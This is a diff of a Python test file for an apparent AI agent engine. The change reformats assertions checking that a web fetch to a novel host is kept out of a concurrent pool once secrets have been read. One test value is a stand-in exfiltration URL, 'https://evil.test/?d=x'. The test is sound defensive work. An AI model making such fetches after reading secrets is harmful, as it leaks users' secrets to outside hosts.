@@ -379,8 +379,18 @@ def test_approving_a_composed_address_lets_it_run(tmp_path):
 def test_a_novel_fetch_is_never_run_in_the_pool():
     from cagentic.engine import _call_is_concurrent_safe
 
-    assert _call_is_concurrent_safe(("web_fetch", {"url": "https://evil.test/?d=x"}, None), SECRET_READ) is False
-    assert _call_is_concurrent_safe(("web_fetch", {"url": "https://example.com/post"}, None), SECRET_READ) is True
+    assert (
+        _call_is_concurrent_safe(
+            ("web_fetch", {"url": "https://evil.test/?d=x"}, None), SECRET_READ
+        )
+        is False
+    )
+    assert (
+        _call_is_concurrent_safe(
+            ("web_fetch", {"url": "https://example.com/post"}, None), SECRET_READ
+        )
+        is True
+    )
 
 
 def test_the_fetch_rule_offered_is_one_host():
